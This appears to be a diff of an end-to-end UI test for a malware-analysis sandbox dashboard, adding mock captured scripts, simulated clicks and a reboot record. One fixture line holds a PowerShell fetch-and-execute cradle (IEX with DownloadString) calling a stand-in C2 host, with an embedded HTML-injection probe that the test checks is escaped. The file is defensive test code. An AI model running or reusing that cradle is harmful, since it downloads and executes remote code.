@@ -66,7 +66,7 @@ const network = {
 };
 state.sandboxes.e1 = runningSandbox('e1', 40);
 state.sandboxArtifacts = {
-  'sb-e1': { status: 'RUNNING', note: null, intervalS: 60, screenshots: shots, processes: { at: t(11), firstAt: t(0), lists: 12, current: [], appeared }, sysmon, captureEnabled: true, network },
+  'sb-e1': { status: 'RUNNING', note: null, intervalS: 60, screenshots: shots, processes: { at: t(11), firstAt: t(0), lists: 12, current: [], appeared }, sysmon, captureEnabled: true, network, interaction: { clicks: [{ time: t(3), app: 'setup', window: 'Setup', button: 'Avançar' }] }, reboot: { status: 'DONE', at: t(5), dueAt: null } },
   'sb-e4': { status: 'RUNNING', note: 'o qemu-guest-agent não respondeu na VM (instalado e rodando no template?)', intervalS: 60, screenshots: shots.slice(0, 2), processes: null, sysmon: null, captureEnabled: true, network: { status: 'FAILED', error: 'sniffer do MikroTik: o RouterOS recusou o usuário ou a senha', mac: 'BC:24:11:00:23:8E', packets: null, bytes: null, truncated: false, startedAt: t(0), stoppedAt: t(0), pcap: false, ids: null } },
   'sb-e3': { status: 'RUNNING', note: null, intervalS: 60, screenshots: [], processes: { at: t(1), firstAt: t(0), lists: 2, current: [], appeared: [] }, sysmon: { at: t(1), available: false, reason: 'Sysmon não instalado no template (canal Microsoft-Windows-Sysmon/Operational ausente)' } },
 };
@@ -79,6 +79,27 @@ ATTACK.techniques.push(
   { id: 'T1105', name: 'Ingress Tool Transfer', tactics: ['command-and-control'] },
   { id: 'T1547.001', name: 'Registry Run Keys / Startup Folder', tactics: ['persistence'] },
 );
+state.sandboxScripts = {
+  'sb-e1': {
+    enabled: true,
+    error: null,
+    scripts: [
+      {
+        id: 'sc1', source: 'powershell', time: new Date(Date.UTC(2026, 10, 13, 12, 0, 5)).toISOString(), pid: 4512, image: 'C:\\Windows\\powershell.exe', sample: true, app: 'PowerShell', name: null,
+        sha256: 'ef'.repeat(32), size: 90, truncated: false, text: 'IEX (New-Object Net.WebClient).DownloadString("http://c2.example/<img src=x>")', cut: false, childEntryId: null,
+        analysis: { language: 'powershell', risk: 'high', urls: ['http://c2.example/a'], findings: [{ name: 'DownloadString', why: 'baixa conteúdo da internet', kind: 'download', layer: 0 }] },
+      },
+      {
+        id: 'sc2', source: 'amsi', time: new Date(Date.UTC(2026, 10, 13, 12, 0, 6)).toISOString(), pid: 4512, image: 'C:\\Windows\\powershell.exe', sample: true, app: 'DotNet', name: 'Stage2',
+        sha256: '0a'.repeat(32), size: 4096, truncated: false, text: null, cut: false, childEntryId: 'e2', analysis: null,
+      },
+      {
+        id: 'sc3', source: 'powershell', time: new Date(Date.UTC(2026, 10, 13, 12, 0, 7)).toISOString(), pid: 9, image: null, sample: false, app: 'PowerShell', name: null,
+        sha256: '0b'.repeat(32), size: 10, truncated: false, text: 'Get-Date', cut: false, childEntryId: null, analysis: null,
+      },
+    ],
+  },
+};
 const trafficEvent = (seq, kind, extra) => ({
   seq, kind, time: new Date(Date.UTC(2026, 10, 13, 12, 0, seq)).toISOString(), proto: 'tcp', dst: '198.18.0.12', dstPort: 443, host: 'api.telegram.org', tls: true, simulated: true, by: [], ...extra,
 });
@@ -205,7 +226,24 @@ expect(
   await behavior.locator('.dl-behavior__matrix').innerText(),
 );
 await behavior.screenshot({ path: `${OUT}/sandbox-comportamento.png` });
-const traffic = block.locator('details.dl-traffic').first();
+const scripts = block.locator('details.dl-scripts');
+const lines = scripts.locator('.dl-traffic__list > li');
+expect('scripts: de início, só os da amostra', (await lines.count()) === 2);
+await lines.nth(0).locator('summary').click();
+const scriptText = (await lines.nth(0).innerText()).replace(/\s+/g, ' ');
+expect(
+  'script: risco, achado e texto, sem virar HTML',
+  scriptText.includes('Risco alto') && scriptText.includes('baixa conteúdo da internet') && scriptText.includes('<img src=x>') && (await lines.nth(0).locator('img').count()) === 0,
+  scriptText,
+);
+await lines.nth(1).locator('summary').click();
+expect('assembly .NET: a amostra filha', (await lines.nth(1).locator('a[href="/entries/e2"]').count()) === 1);
+await scripts.screenshot({ path: `${OUT}/sandbox-scripts.png` });
+await scripts.locator('button', { hasText: 'Mostrar também os do Windows (1)' }).click();
+expect('os do Windows, a pedido', (await lines.count()) === 3);
+const clicks = block.locator('table[aria-label="Cliques do usuário simulado"]');
+expect('cliques do usuário simulado e o reinício', (await clicks.innerText()).includes('Avançar') && (await block.innerText()).includes('Windows reiniciado às'));
+const traffic = block.locator('details.dl-traffic:not(.dl-scripts)').first();
 const talks = traffic.locator('.dl-traffic__list > li');
 expect('conversas: o modo e as três linhas', (await traffic.innerText()).includes('Internet simulada') && (await talks.count()) === 3);
 await talks.nth(1).locator('summary').click();
@@ -221,7 +259,7 @@ expect('e-mail: conta, senha e corpo binário em hexadecimal', mailRow.includes(
 expect('chaves do TLS para baixar', (await traffic.locator('a[href="/api/sandbox/sb-e1/network/keys"]').count()) === 1);
 await traffic.screenshot({ path: `${OUT}/sandbox-trafego.png` });
 await traffic.locator('.dl-traffic__kinds button', { hasText: 'E-mail' }).click();
-await page.waitForFunction(() => document.querySelectorAll('.dl-traffic__list > li').length === 1);
+await page.waitForFunction(() => document.querySelectorAll('.dl-traffic:not(.dl-scripts) .dl-traffic__list > li').length === 1);
 expect('filtro por tipo', (await talks.first().innerText()).includes('mail.vitima.com'));
 const dropped = block.locator('details.dl-dropped');
 const droppedText = (await dropped.innerText()).replace(/\s+/g, ' ');
